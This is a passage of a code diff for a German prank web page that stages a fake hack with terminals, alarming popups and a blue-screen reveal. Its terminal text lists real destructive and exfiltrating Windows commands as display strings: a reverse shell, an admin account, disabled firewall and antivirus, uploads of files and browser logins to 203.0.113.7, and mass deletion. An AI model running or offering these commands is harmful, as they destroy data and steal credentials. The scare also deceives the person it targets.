@@ -8,15 +8,16 @@
   FAKE-HACK-PRANK  ·  reiner Spaß, verändert NICHTS am Rechner.
   Startet automatisch beim Öffnen. Alles ist nur Anzeige im Browserfenster:
   keine Dateizugriffe, kein Netzwerk, keine Installation, nichts wird gespeichert.
-  Tipp: F11 drücken (oder Datei per Doppelklick öffnen und einmal klicken), dann wirkt es wie ein echter Desktop.
-  Notausgang: Esc oder Q -> sofort die Auflösung. Nach ca. 90 Sekunden löst es sich von selbst auf.
+  Tipp: F11 drücken (oder einmal klicken), dann wirkt es wie ein echter Desktop.
+  Notausgang: Esc oder Q -> springt sofort zum Blue Screen mit der Auflösung (steht im unteren Textfeld).
+  Nach ca. 90 Sekunden kommt die Auflösung automatisch.
 -->
 <style>
-  :root { --red:#ff3b30; --green:#3ddc84; --panel:#161a20; --line:#272d36; --txt:#d7dde6; }
+  :root { --red:#c0261a; }
   * { box-sizing:border-box; }
-  html,body { margin:0; height:100%; background:#000; color:var(--txt); overflow:hidden; cursor:default; user-select:none;
-    font:14px/1.45 system-ui,-apple-system,"Segoe UI",Roboto,sans-serif; }
-  .mono { font-family: ui-monospace,"Cascadia Mono",Consolas,Menlo,monospace; }
+  html,body { margin:0; height:100%; background:#000; overflow:hidden; cursor:default; user-select:none;
+    font:14px/1.45 "Segoe UI",system-ui,-apple-system,Roboto,sans-serif; }
+  .mono { font-family: Consolas,ui-monospace,"Cascadia Mono",Menlo,monospace; }
 
   /* Desktop */
   #desktop { position:fixed; inset:0 0 44px 0; background:
@@ -29,13 +30,13 @@
   .icon.sel { background:rgba(255,255,255,.22); outline:1px solid rgba(255,255,255,.4); }
 
   /* Taskleiste (Aero-Glas, generisch, ohne Marken) */
-  #taskbar { position:fixed; left:0; right:0; bottom:0; height:44px; display:flex; align-items:center; gap:6px; padding:0 8px; z-index:50;
+  #taskbar { position:fixed; left:0; right:0; bottom:0; height:44px; display:flex; align-items:center; gap:6px; padding:0 8px; z-index:5000;
     background:linear-gradient(180deg,rgba(135,170,210,.93) 0%,rgba(58,92,138,.95) 48%,rgba(28,52,92,.97) 52%,rgba(40,70,115,.97) 100%); border-top:1px solid rgba(255,255,255,.55); }
   #startbtn { width:36px; height:36px; border-radius:50%; margin-right:6px; box-shadow:0 0 0 2px rgba(255,255,255,.45), 0 2px 6px rgba(0,0,0,.5);
     background:radial-gradient(circle at 35% 28%,#c8ecff 0%,#4ea3ea 35%,#1f66c8 65%,#0c3a86 100%); }
-  .tb { padding:5px 14px; min-width:110px; max-width:170px; border-radius:4px; font-size:12.5px; color:#fff; text-shadow:0 1px 2px #000; white-space:nowrap; overflow:hidden; text-overflow:ellipsis;
+  #tasks { display:flex; gap:6px; overflow:hidden; }
+  .tb { padding:5px 12px; min-width:96px; max-width:150px; border-radius:4px; font-size:12.5px; color:#fff; text-shadow:0 1px 2px #000; white-space:nowrap; overflow:hidden; text-overflow:ellipsis;
     background:linear-gradient(180deg,rgba(255,255,255,.42),rgba(255,255,255,.12)); border:1px solid rgba(255,255,255,.5); animation:tabin .25s ease-out; }
-  .tb.bad { background:linear-gradient(180deg,rgba(255,150,130,.6),rgba(200,50,40,.35)); border-color:#ffb4a8; }
   #clock { margin-left:auto; padding:0 10px; color:#fff; font-size:12px; text-align:center; line-height:1.2; text-shadow:0 1px 2px #000; }
 
   /* Fenster im Aero-Stil */
@@ -48,7 +49,7 @@
   .wc i { font-style:normal; width:28px; height:19px; text-align:center; font:12px/17px Arial; color:#222; border:1px solid #3a5878; border-top:0;
     background:linear-gradient(180deg,#e6eff9 0%,#b7cde6 48%,#9db9d9 52%,#c3d7ee 100%); text-shadow:none; }
   .wc i:first-child { border-radius:0 0 0 5px; } .wc i + i { border-left:0; }
-  .wc i.x { width:44px; border-radius:0 5px 0 0; border-radius:0 0 5px 0; color:#fff; border-color:#4d0d0a; font-weight:bold;
+  .wc i.x { width:44px; border-radius:0 0 5px 0; color:#fff; border-color:#4d0d0a; font-weight:bold;
     background:linear-gradient(180deg,#e8a090 0%,#cf4b3a 45%,#b02a1a 55%,#d4604c 100%); text-shadow:0 0 3px #400; }
   .cl { flex:1; min-height:0; display:flex; flex-direction:column; background:#fff; border:1px solid #5d7ea5; overflow:hidden; }
   .cl.dark { background:#0c0c0c; }
@@ -58,23 +59,26 @@
   .body h2 { margin:0 0 6px; font-size:14px; color:#1e3a5f; font-weight:600; }
   #wfiles { left:11vw; top:8vh; width:40vw; height:52vh; z-index:11; }
   #browser { left:21vw; top:5vh; width:62vw; height:70vh; z-index:12; }
-  #term { right:4vw; bottom:8vh; width:min(720px,46vw); height:min(400px,50vh); z-index:20; }
   #tabs { display:flex; gap:2px; padding:6px 6px 0; background:#dfe8f3; min-height:34px; overflow:hidden; }
   .tab { flex:0 1 170px; min-width:60px; padding:6px 12px; background:#c6d4e6; border:1px solid #a3b6cc; border-bottom:0; border-radius:6px 6px 0 0; white-space:nowrap; overflow:hidden; text-overflow:ellipsis; font-size:12.5px; color:#333; animation:tabin .25s ease-out; }
   .tab.active { background:#fff; color:#000; }
-  .tab.bad { color:#c0261a; }
+  .tab.bad { color:var(--red); }
   @keyframes tabin { from { transform:translateY(14px); opacity:0; } to { transform:none; opacity:1; } }
   #bar { display:flex; gap:10px; align-items:center; padding:6px 10px; background:#fff; border-bottom:1px solid #d5d5d5; color:#444; }
   #url { flex:1; border:1px solid #a8b8cc; border-radius:3px; padding:3px 10px; color:#333; font-size:12px; white-space:nowrap; overflow:hidden; text-overflow:ellipsis; background:#fff; }
   .row { display:flex; justify-content:space-between; padding:4px 8px; border-bottom:1px solid #eef2f7; }
   .row span:last-child { color:#666; }
-  .row.bad { color:#c0261a; background:#fde8e6; }
-  .row.bad span:last-child { color:#c0261a; }
-  #out { flex:1; padding:8px 10px; overflow:hidden; color:#cfcfcf; font-size:12.5px; white-space:pre-wrap; word-break:break-all; display:flex; flex-direction:column; justify-content:flex-end; }
-  #out .err { color:#ff5f56; } #out .dim { color:#8a8a8a; }
+  .row.bad { color:var(--red); background:#fde8e6; }
+  .row.bad span:last-child { color:var(--red); }
 
-  /* Warnfenster im klassischen Windows-Aero-Look (generisch, ohne Logos) */
-  .popup { position:fixed; z-index:30; width:min(400px,86vw); padding:0 7px 7px; color:#000; font:12.5px "Segoe UI",Tahoma,Arial,sans-serif;
+  /* Terminals */
+  .term .wt { font-size:12px; }
+  .tout { flex:1; padding:6px 8px; overflow:hidden; font-size:12px; line-height:1.3; white-space:pre-wrap; word-break:break-all; display:flex; flex-direction:column; justify-content:flex-end; color:#cfcfcf; }
+  .tout .err { color:#ff5f56; } .tout .ok { color:#3ddc84; } .tout .dim { color:#8a8a8a; } .tout .warn { color:#ffd166; }
+  .term.g .tout { color:#3ddc84; } .term.r .tout { color:#ff8a80; } .term.y .tout { color:#ffe082; } .term.c .tout { color:#80deea; }
+
+  /* Meldungsfenster (Aero-Look) */
+  .popup { position:fixed; width:min(400px,86vw); padding:0 7px 7px; color:#000; font:12.5px "Segoe UI",Tahoma,Arial,sans-serif;
     background:linear-gradient(180deg,#a9c9ea 0%,#7ea8d4 45%,#6a98c9 100%); border:1px solid #1f3f63; border-radius:7px 7px 2px 2px;
     box-shadow:inset 0 0 0 1px rgba(255,255,255,.55), 0 10px 30px rgba(0,0,0,.65); animation:pop .15s ease-out; }
   .popup .pt { height:28px; display:flex; align-items:center; justify-content:space-between; padding-left:4px; font-size:13px; text-shadow:0 0 9px #fff,0 0 3px #fff; }
@@ -84,34 +88,30 @@
   .popup .pm { display:flex; align-items:center; gap:14px; min-height:62px; font-size:13px; }
   .popup .ic { flex:0 0 34px; width:34px; height:34px; border-radius:50%; color:#fff; font:bold 22px/33px Arial; text-align:center;
     background:radial-gradient(circle at 35% 30%,#ff9a8a 0%,#d9291a 55%,#8e1409 100%); border:1px solid #7a1208; box-shadow:0 1px 2px rgba(0,0,0,.4); }
+  .popup .ic.warn { background:radial-gradient(circle at 35% 30%,#ffe9a0 0%,#f2b81c 55%,#a87400 100%); border-color:#8a6000; color:#3a2800; }
   .popup .pr { text-align:right; margin-top:14px; }
   .popup .btn { display:inline-block; min-width:84px; padding:3px 12px; text-align:center; border:1px solid #707070; border-radius:3px; font-size:12.5px;
     background:linear-gradient(180deg,#f6f6f6 0%,#e4e4e4 48%,#d0d0d0 52%,#bdbdbd 100%); box-shadow:inset 0 0 0 1px #fff; }
   @keyframes pop { from { transform:scale(.96); opacity:0; } to { transform:none; opacity:1; } }
 
-  /* Vollbild-Drohung */
-  #doom { position:fixed; inset:0; z-index:60; background:#120000; display:none; place-items:center; text-align:center; padding:24px; }
-  #doom h1 { margin:0; color:var(--red); font-size:clamp(26px,5.4vw,66px); letter-spacing:.03em; animation:pulse 1.6s ease-in-out infinite; }
-  #doom p { color:#ffb4ae; font-size:clamp(14px,2vw,22px); margin:14px 0; }
-  #doom .big { font-size:clamp(30px,5vw,60px); color:#fff; }
-  #bar2 { width:min(560px,80vw); height:14px; margin:18px auto 0; background:#2a0f0f; border:1px solid var(--red); border-radius:7px; overflow:hidden; }
-  #fill { height:100%; width:0; background:var(--red); }
-  @keyframes pulse { 50% { opacity:.55; } }
   .glitch { animation:jit .5s steps(2) infinite; }
-  @keyframes jit { 0% { transform:translate(0,0); } 50% { transform:translate(-2px,1px); } 100% { transform:translate(1px,-1px); } }
-  .cursor { display:inline-block; width:8px; height:14px; background:#37e07a; vertical-align:-2px; animation:blink 1s steps(1) infinite; }
-  @keyframes blink { 50% { opacity:0; } }
+  @keyframes jit { 0% { transform:translate(0,0); } 50% { transform:translate(-3px,1px); } 100% { transform:translate(2px,-2px); } }
+  #black { position:fixed; inset:0; background:#000; z-index:9000; display:none; }
 
-  /* Auflösung im Blue-Screen-Look (aber mit Smiley statt Fehler) */
-  #reveal { position:fixed; inset:0; z-index:200; background:#0a64c8; display:none; align-items:center; padding:0 8vw; color:#fff; font-family:"Segoe UI",system-ui,sans-serif; user-select:text; }
-  #reveal .smile { font-size:clamp(90px,18vw,220px); line-height:1; margin:0 0 .1em; font-weight:300; }
-  #reveal h1 { font-size:clamp(22px,3.4vw,40px); font-weight:400; margin:0 0 .6em; max-width:26em; line-height:1.3; }
-  #reveal p { font-size:clamp(14px,1.7vw,20px); margin:.3em 0; opacity:.95; max-width:34em; }
-  #reveal .pct { font-size:clamp(18px,2.4vw,28px); margin:1em 0; }
-  #reveal button { font:600 14px system-ui; margin:14px 10px 0 0; padding:9px 20px; border:2px solid #fff; border-radius:4px; background:transparent; color:#fff; cursor:pointer; }
-  #reveal button:hover { background:rgba(255,255,255,.18); }
+  /* Original-Blue-Screen-Look (Auflösung steht im unteren Textfeld) */
+  #bsod { position:fixed; inset:0; z-index:9500; background:#0078d7; display:none; color:#fff; cursor:none;
+    font-family:"Segoe UI","Segoe UI Semilight",system-ui,sans-serif; user-select:text; }
+  #bsod .in { position:absolute; left:8.6vw; top:9vh; right:8vw; }
+  #bsod .face { font-size:clamp(80px,22vh,260px); line-height:1; font-weight:300; margin:0 0 .13em; }
+  #bsod .bm { font-size:clamp(16px,3.4vh,34px); line-height:1.35; margin:0 0 1.4em; max-width:30em; font-weight:300; }
+  #bsod .bp { font-size:clamp(16px,3.4vh,34px); margin:0 0 1.5em; font-weight:300; }
+  #bsod .bf { display:flex; gap:1.4vw; align-items:flex-start; }
+  #bsod canvas { flex:0 0 auto; width:clamp(64px,11vh,120px); height:clamp(64px,11vh,120px); background:#fff; padding:3px; image-rendering:pixelated; }
+  #bsod .bt { font-size:clamp(12px,2.1vh,21px); line-height:1.5; max-width:46em; }
+  #bsod .bt p { margin:0 0 .5em; }
+  #bsod .bt b { font-weight:600; }
 
-  @media (prefers-reduced-motion: reduce) { .glitch,#doom h1,.cursor { animation:none; } }
+  @media (prefers-reduced-motion: reduce) { .glitch { animation:none; } }
 </style>
 </head>
 <body>
@@ -120,7 +120,7 @@
   <div id="icons"></div>
 
   <div id="wfiles" class="win">
-    <div class="wt"><span id="wftitle">Dokumente</span><span class="wc"><i>–</i><i>▢</i><i class="x">✕</i></span></div>
+    <div class="wt"><span>Dokumente</span><span class="wc"><i>–</i><i>▢</i><i class="x">✕</i></span></div>
     <div class="cl">
       <div class="menu">Datei Bearbeiten Ansicht Extras Hilfe</div>
       <div class="addr">📁 Computer ▸ Benutzer ▸ Dokumente</div>
@@ -136,37 +136,29 @@
       <div class="body" id="page"></div>
     </div>
   </div>
-
-  <div id="term" class="win mono">
-    <div class="wt"><span>Eingabeaufforderung</span><span class="wc"><i>–</i><i>▢</i><i class="x">✕</i></span></div>
-    <div class="cl dark"><div id="out"></div></div>
-  </div>
 </div>
 
 <div id="taskbar">
   <div id="startbtn"></div>
-  <div id="tasks" style="display:flex;gap:6px"></div>
+  <div id="tasks"></div>
   <div id="clock" class="mono"><div id="ct">--:--</div><div id="cd"></div></div>
 </div>
 
-<div id="doom">
-  <div>
-    <h1 id="dT">⚠ SYSTEM KOMPROMITTIERT</h1>
-    <p id="dM">Dieser Computer wurde übernommen.</p>
-    <p class="mono">Dateien beschädigt: <span id="pct">0</span></p>
-    <div id="bar2"><div id="fill"></div></div>
-    <p class="big mono" id="count">00:30</p>
-  </div>
-</div>
+<div id="black"></div>
 
-<div id="reveal">
-  <div>
-    <div class="smile">:)</div>
-    <h1>Reingelegt! Dein PC ist völlig in Ordnung.</h1>
-    <p class="pct">100 % Prank abgeschlossen</p>
-    <p>Es wurde nichts gelöscht, gelesen oder verändert. Das war nur ein Prank: erst täuschend echt, dann immer absurder.</p>
-    <p>Du musst nichts neu starten. Wirklich. Diesmal ist es nur ein Smiley.</p>
-    <button id="again">Nochmal</button><button id="close">Schließen</button>
+<div id="bsod">
+  <div class="in">
+    <div class="face">:(</div>
+    <p class="bm">Auf Ihrem PC ist ein Problem aufgetreten, und der PC muss neu gestartet werden. Wir sammeln nur einige Fehlerinformationen, und dann wird der Neustart für Sie ausgeführt.</p>
+    <p class="bp"><span id="bpct">0</span> % abgeschlossen</p>
+    <div class="bf">
+      <canvas id="qr" width="29" height="29"></canvas>
+      <div class="bt">
+        <p><b>Das war nur ein Prank!</b> Dein PC ist völlig in Ordnung – es wurde nichts gelöscht, gelesen oder verändert. Alle Fenster, Terminals und Meldungen eben waren nur Show.</p>
+        <p>Wenn du dich erschreckt hast, gib diese Informationen an den Prankster weiter. Eine Taste beendet diesen Bildschirm, mit R startet der Prank von vorn:</p>
+        <p>Stoppcode: <b>PRANK_ERFOLGREICH_DURCHGEFUEHRT</b> (0xFA4E0001)</p>
+      </div>
+    </div>
   </div>
 </div>
 
@@ -174,22 +166,22 @@
 (() => {
   const $ = id => document.getElementById(id);
   const sleep = ms => new Promise(r => setTimeout(r, ms));
-  let aborted = false, running = false, fsTried = false, runId = 0;
+  const rnd = (a, b) => a + Math.random() * (b - a);
+  let aborted = false, running = false, fsTried = false, bsodOn = false, bsodSkip = false, zTop = 100;
   const wait = async ms => { const end = Date.now() + ms; while (Date.now() < end) { if (aborted) throw 'abort'; await sleep(40); } };
 
-  const tabsEl = $('tabs'), page = $('page'), out = $('out'), url = $('url'), icons = $('icons'), tasks = $('tasks');
+  const tabsEl = $('tabs'), page = $('page'), url = $('url'), icons = $('icons'), tasks = $('tasks'), desktop = $('desktop');
 
   const FILES = [
     ['Bewerbung_final.docx','48 KB'],['Steuererklärung_2025.pdf','1,2 MB'],['Urlaub_Fotos.zip','340 MB'],
     ['Passwörter.txt','2 KB'],['Hausarbeit_Entwurf.docx','76 KB'],['Rechnungen_2026.xlsx','220 KB'],
     ['Familie_Video.mp4','1,8 GB'],['Zeugnisse_Scan.pdf','5,4 MB'],['Notizen.txt','9 KB'],['Musik_Playlist.m3u','4 KB'],
   ];
-  const TABS = ['Startseite','Meine Dateien','Fotos','Downloads','Browser-Verlauf','Gespeicherte Logins'];
-  const ICONS = [['🗑️','Papierkorb'],['📁','Dokumente'],['🖼️','Fotos'],['⬇️','Downloads'],['🌐','Browser'],['⌨️','Terminal']];
+  const TABS = ['Startseite','Meine Dateien','Fotos','Downloads'];
+  const ICONS = [['🗑️','Papierkorb'],['📁','Dokumente'],['🖼️','Fotos'],['⬇️','Downloads'],['🌐','Browser'],['⌨️','Eingabeaufforderung']];
   const GLYPHS = '▒░▓█▌▐#%@&';
   const corrupt = s => [...s].map(c => Math.random() < .55 ? GLYPHS[Math.floor(Math.random()*GLYPHS.length)] : c).join('');
 
-  /* Uhr (echte Uhrzeit des Rechners, nur Anzeige) */
   function tick() { const d = new Date(); $('ct').textContent = d.toLocaleTimeString('de-DE',{hour:'2-digit',minute:'2-digit'}); $('cd').textContent = d.toLocaleDateString('de-DE'); }
   tick(); setInterval(tick, 10000);
 
@@ -198,159 +190,254 @@
     ICONS.forEach(([g, n], i) => { const d = document.createElement('div'); d.className = 'icon'; d.id = 'ic' + i;
       const a = document.createElement('div'); a.className = 'g'; a.textContent = g; const b = document.createElement('div'); b.textContent = n; d.append(a, b); icons.appendChild(d); });
   }
-  const setIconLabel = (i, t) => { const d = $('ic' + i); if (d) d.lastChild.textContent = t; };
-  async function selectIcon(i) { const d = $('ic' + i); if (!d) return; d.classList.add('sel'); await wait(900); d.classList.remove('sel'); }
+  async function selectIcon(i) { const d = $('ic' + i); if (!d) return; d.classList.add('sel'); await wait(800); d.classList.remove('sel'); }
 
-  function reset() {
-    ['wfiles','browser','term'].forEach(id => $(id).classList.remove('open'));
-    tabsEl.textContent = ''; page.textContent = ''; out.textContent = ''; $('wfbody').textContent = ''; tasks.textContent = '';
-    $('doom').style.display = 'none'; $('reveal').style.display = 'none';
-    document.querySelectorAll('.popup').forEach(p => p.remove());
-    $('desktop').classList.remove('glitch'); $('fill').style.width = '0'; $('pct').textContent = '0';
-    buildIcons();
+  /* ---- Fenster & Terminals ---- */
+  function openWin(el, label) {
+    el.classList.add('open'); el.style.zIndex = ++zTop;
+    const t = document.createElement('div'); t.className = 'tb'; t.textContent = label; tasks.appendChild(t);
   }
-
-  function openWin(id, label, bad) {
-    $(id).classList.add('open');
-    const t = document.createElement('div'); t.className = 'tb' + (bad ? ' bad' : ''); t.textContent = label; tasks.appendChild(t); return t;
+  function makeTerm(title, cls, l, t, w, h) {
+    const win = document.createElement('div'); win.className = 'win term mono ' + cls;
+    win.style.cssText = `left:${l}vw;top:${t}vh;width:${w}vw;height:${h}vh`;
+    win.innerHTML = '<div class="wt"><span></span><span class="wc"><i>–</i><i>▢</i><i class="x">✕</i></span></div><div class="cl dark"><div class="tout"></div></div>';
+    win.querySelector('.wt span').textContent = title;
+    desktop.appendChild(win);
+    return { win, out: win.querySelector('.tout'), title };
   }
-
-  function addTab(name) {
-    tabsEl.querySelectorAll('.tab').forEach(t => t.classList.remove('active'));
-    const t = document.createElement('div'); t.className = 'tab active'; t.textContent = name; tabsEl.appendChild(t); return t;
+  function tprint(T, text, cls) { const d = document.createElement('div'); d.textContent = text; if (cls) d.className = cls; T.out.appendChild(d); while (T.out.children.length > 60) T.out.removeChild(T.out.firstChild); }
+  async function ttype(T, cmd) {
+    const line = document.createElement('div'); line.textContent = T.prompt; T.out.appendChild(line);
+    for (const c of cmd) { line.textContent += c; await wait(rnd(25, 75)); }
+    await wait(rnd(250, 500));
   }
-
-  function fillList(container, title) {
-    container.textContent = '';
-    const h = document.createElement('h2'); h.textContent = title; container.appendChild(h);
-    FILES.forEach(([n, s]) => {
-      const r = document.createElement('div'); r.className = 'row';
-      const a = document.createElement('span'); a.textContent = n; const b = document.createElement('span'); b.textContent = s;
-      r.append(a, b); container.appendChild(r);
-    });
-  }
-
-  async function corruptRows(container) {
-    for (const r of [...container.querySelectorAll('.row')]) {
-      if (Math.random() < .8) { r.classList.add('bad'); r.firstChild.textContent = corrupt(r.firstChild.textContent); r.lastChild.textContent = 'BESCHÄDIGT'; await wait(130); }
+  async function runTerm(T, startMs, lines, phaseEnd) {
+    await wait(startMs);
+    openWin(T.win, T.title);
+    for (const L of lines) {
+      if (Date.now() > phaseEnd) return;
+      const [kind, a, b, c] = L;
+      if (kind === 'cmd') await ttype(T, a);
+      else if (kind === 'out') { tprint(T, a, b); await wait(rnd(90, 260)); }
+      else if (kind === 'bar') { const steps = b || 12, d = c || 110;
+        for (let i = 0; i <= steps; i++) { tprint(T, `${a} [${'#'.repeat(i)}${'.'.repeat(steps - i)}] ${Math.round(i / steps * 100)}%`, 'dim'); await wait(d + rnd(0, 60)); if (Date.now() > phaseEnd) return; } }
+      else if (kind === 'wait') await wait(a);
     }
   }
 
-  function popup(title, msg, x, y, btn) {
-    const p = document.createElement('div'); p.className = 'popup'; p.style.left = x + 'vw'; p.style.top = y + 'vh';
+  /* ---- Inhalte der Terminals (nur Text, nichts davon wird ausgeführt) ---- */
+  const HACK = [
+    ['cmd','nmap -sS -p- -T4 192.168.0.1'],
+    ['out','Starting Nmap 7.94 ( https://nmap.org ) at 2026-12-08 11:31'],
+    ['out','Nmap scan report for 192.168.0.1'], ['out','Host is up (0.0011s latency).'],
+    ['out','PORT      STATE SERVICE'], ['out','135/tcp   open  msrpc'], ['out','139/tcp   open  netbios-ssn'],
+    ['out','445/tcp   open  microsoft-ds'], ['out','3389/tcp  open  ms-wbt-server'],
+    ['out','Nmap done: 1 IP address (1 host up) scanned in 14.21 seconds'],
+    ['cmd','exploit.exe -t 192.168.0.1 -p 445 --payload windows/x64/shell_reverse_tcp'],
+    ['out','[*] Starting reverse handler on 192.168.0.23:4444'],
+    ['out','[*] Sending stage (201283 bytes) to 192.168.0.1'],
+    ['out','[+] Command shell session 1 opened (192.168.0.23:4444)'],
+    ['out','[+] Rechte erweitert: NT AUTHORITY\\SYSTEM','err'],
+    ['cmd','whoami /priv'],
+    ['out','SeDebugPrivilege           Programme debuggen        Aktiviert'],
+    ['out','SeBackupPrivilege          Dateien und Verz. sichern Aktiviert'],
+    ['out','SeTakeOwnershipPrivilege   Besitz von Dateien        Aktiviert'],
+    ['cmd','net user svc_update Kennwort123! /add'], ['out','Der Befehl wurde erfolgreich ausgeführt.'],
+    ['cmd','net localgroup Administratoren svc_update /add'], ['out','Der Befehl wurde erfolgreich ausgeführt.'],
+    ['cmd','netsh advfirewall set allprofiles state off'], ['out','OK'],
+    ['cmd','reg add HKLM\\SOFTWARE\\Policies\\Microsoft\\Windows /v DisableAntiSpyware /d 1'],
+    ['out','Der Vorgang wurde erfolgreich beendet.'], ['out','[+] Persistenz eingerichtet','err'],
+  ];
+  const UPLOAD = [
+    ['cmd','tar -cf beute.tar Dokumente Fotos Downloads'],
+    ['out','Dokumente\\Bewerbung_final.docx'], ['out','Dokumente\\Steuererklärung_2025.pdf'], ['out','Fotos\\Urlaub_Fotos.zip'], ['out','Downloads\\Zeugnisse_Scan.pdf'],
+    ['cmd','curl -T beute.tar ftp://203.0.113.7/eingang/'],
+    ['out','  % Total    % Received % Xferd  Average Speed   Time    Time'],
+    ['out','100  842M    0     0  100  842M      0  3126k  --:--:--  0:04:31','dim'],
+    ['bar','Upload beute.tar', 14, 150],
+    ['out','226 Transfer complete.','ok'],
+    ['cmd','copy "%APPDATA%\\Browser\\Login Data" \\\\203.0.113.7\\eingang\\'],
+    ['out','        1 Datei(en) kopiert.'],
+    ['cmd','copy "%USERPROFILE%\\Documents\\Passwörter.txt" \\\\203.0.113.7\\eingang\\'],
+    ['out','        1 Datei(en) kopiert.'],
+    ['out','[!] Verbindung zu 203.0.113.7: 4 Dateien, 842,6 MB übertragen','warn'],
+    ['cmd','curl -T cookies.sqlite ftp://203.0.113.7/eingang/'],
+    ['bar','Upload cookies.sqlite', 10, 130], ['out','226 Transfer complete.','ok'],
+  ];
+  const DELETE = [
+    ['cmd','taskkill /f /im MsMpEng.exe'],
+    ['out','ERFOLGREICH: Der Prozess "MsMpEng.exe" mit PID 3412 wurde beendet.'],
+    ['cmd','del /f /s /q "C:\\Program Files\\*"'],
+    ['out','Gelöscht: C:\\Program Files\\Google\\Chrome\\Application\\chrome.exe'],
+    ['out','Gelöscht: C:\\Program Files\\Mozilla Firefox\\firefox.exe'],
+    ['out','Gelöscht: C:\\Program Files\\VideoLAN\\VLC\\vlc.exe'],
+    ['out','Gelöscht: C:\\Program Files\\7-Zip\\7z.exe'],
+    ['out','Gelöscht: C:\\Program Files\\Adobe\\Acrobat Reader\\AcroRd32.exe'],
+    ['out','Zugriff verweigert: C:\\Program Files\\Steam\\steam.exe','err'],
+    ['out','Gelöscht: C:\\Program Files\\Steam\\steam.exe'],
+    ['out','Gelöscht: C:\\Program Files\\Discord\\Discord.exe'],
+    ['out','Gelöscht: C:\\Program Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE'],
+    ['out','Gelöscht: C:\\Program Files\\Microsoft Office\\root\\Office16\\EXCEL.EXE'],
+    ['cmd','del /f /s /q "C:\\Program Files (x86)\\*"'],
+    ['out','Gelöscht: C:\\Program Files (x86)\\Spotify\\Spotify.exe'],
+    ['out','Gelöscht: C:\\Program Files (x86)\\Zoom\\bin\\Zoom.exe'],
+    ['out','Gelöscht: C:\\Program Files (x86)\\Epic Games\\Launcher\\EpicGamesLauncher.exe'],
+    ['cmd','rd /s /q "C:\\Windows\\System32\\drivers"'],
+    ['out','Das Verzeichnis ist nicht leer. Löschvorgang wird erzwungen.','err'],
+    ['out','Gelöscht: C:\\Windows\\System32\\drivers\\ntfs.sys','err'],
+    ['out','Gelöscht: C:\\Windows\\System32\\drivers\\tcpip.sys','err'],
+    ['out','Gelöscht: C:\\Windows\\System32\\drivers\\disk.sys','err'],
+  ];
+  const CORRUPT = [
+    ['cmd','corrupt.exe --target C:\\Windows\\System32 --mode random --bytes 4096'],
+    ['out','[*] Zielverzeichnis: C:\\Windows\\System32 (4 812 Dateien)'],
+    ['out','Schreibe 4096 Byte in kernel32.dll ... OK'], ['out','Schreibe 4096 Byte in ntdll.dll ... OK'],
+    ['out','Schreibe 4096 Byte in user32.dll ... OK'], ['out','Schreibe 4096 Byte in explorer.exe ... OK'],
+    ['out','0x0000: 4D 5A 90 00 03 00 00 00  ->  FF A3 1C 7E 00 9B D2 11','dim'],
+    ['out','0x0010: B8 00 00 00 00 00 00 00  ->  00 00 5A C4 E1 07 3F 88','dim'],
+    ['bar','Beschädige Dateisystem (MFT)', 16, 140],
+    ['out','[!] Sektor 0x0001A3F0: Prüfsummenfehler','err'], ['out','[!] Sektor 0x0001A3F1: Prüfsummenfehler','err'], ['out','[!] Sektor 0x0001A3F2: Prüfsummenfehler','err'],
+    ['cmd','chkdsk C: /f'],
+    ['out','Der Typ des Dateisystems ist NTFS.'],
+    ['out','Der Datenträger enthält Fehler. Die Dateisystemfehler konnten nicht behoben werden.','err'],
+    ['cmd','bcdedit /delete {current} /f'], ['out','Der Vorgang wurde erfolgreich beendet.'],
+    ['cmd','corrupt.exe --target C:\\Users\\Benutzer --mode random'],
+    ['out','Beschädige Bewerbung_final.docx ... OK'], ['out','Beschädige Steuererklärung_2025.pdf ... OK'], ['out','Beschädige Familie_Video.mp4 ... OK'],
+    ['bar','Beschädige Benutzerdaten', 12, 140],
+  ];
+
+  /* ---- Meldungsfenster ---- */
+  function popup(title, msg, x, y, kind, btn) {
+    const all = document.querySelectorAll('.popup'); if (all.length > 9) all[0].remove();
+    const p = document.createElement('div'); p.className = 'popup'; p.style.left = x + 'vw'; p.style.top = y + 'vh'; p.style.zIndex = ++zTop + 1000;
     const pt = document.createElement('div'); pt.className = 'pt';
     const tt = document.createElement('span'); tt.textContent = title; const px = document.createElement('div'); px.className = 'px'; px.textContent = '✕'; pt.append(tt, px);
     const pb = document.createElement('div'); pb.className = 'pb';
     const pm = document.createElement('div'); pm.className = 'pm';
-    const ic = document.createElement('div'); ic.className = 'ic'; ic.textContent = '✕';
+    const ic = document.createElement('div'); ic.className = 'ic' + (kind === 'warn' ? ' warn' : ''); ic.textContent = kind === 'warn' ? '!' : '✕';
     const tx = document.createElement('div'); tx.textContent = msg; pm.append(ic, tx);
     const pr = document.createElement('div'); pr.className = 'pr'; const bt = document.createElement('span'); bt.className = 'btn'; bt.textContent = btn || 'OK'; pr.appendChild(bt);
     pb.append(pm, pr); p.append(pt, pb);
     document.body.appendChild(p); return p;
   }
-
-  async function type(cmd, speed = 45) {
-    const line = document.createElement('div'); line.textContent = 'C:\\Users\\Benutzer> '; out.appendChild(line);
-    for (const c of cmd) { line.textContent += c; await wait(speed + Math.random() * 40); }
-    await wait(250);
+  const POPUPS = [
+    [ 9000, 'Warnung !', 'Dein Computer wurde von einem Virus infiziert.', 36, 24, 'err'],
+    [15000, 'Sicherheitswarnung', 'Ein nicht autorisierter Remotezugriff wurde auf diesem Computer erkannt.', 56, 40, 'warn'],
+    [20000, 'Echtzeitschutz', 'Der Echtzeitschutz wurde deaktiviert. Ihr Computer ist nicht mehr geschützt.', 18, 52, 'warn'],
+    [25000, 'Task-Manager', 'Der Task-Manager wurde vom Administrator deaktiviert.', 62, 18, 'err'],
+    [29000, 'Fehler', 'Das Programm "explorer.exe" reagiert nicht mehr.', 40, 58, 'err'],
+    [33000, 'Datenträgerfehler', 'Der Datenträger C: kann nicht gelesen werden. Das Dateisystem ist beschädigt.', 24, 30, 'err'],
+    [37000, 'Netzwerk', 'Die Verbindung zum Netzwerk wurde unterbrochen. Es wurde eine Verbindung zu 203.0.113.7 hergestellt.', 58, 56, 'warn'],
+    [41000, 'Dokumente', 'Die Datei "Bewerbung_final.docx" kann nicht geöffnet werden, da sie beschädigt ist.', 30, 12, 'err'],
+    [45000, 'Systemfehler', 'Die Datei C:\\Windows\\System32\\config\\SYSTEM ist beschädigt oder fehlt.', 50, 28, 'err'],
+    [49000, 'Firewall', 'Die Firewall wurde deaktiviert. Ein unbekanntes Programm hat Änderungen vorgenommen.', 20, 44, 'warn'],
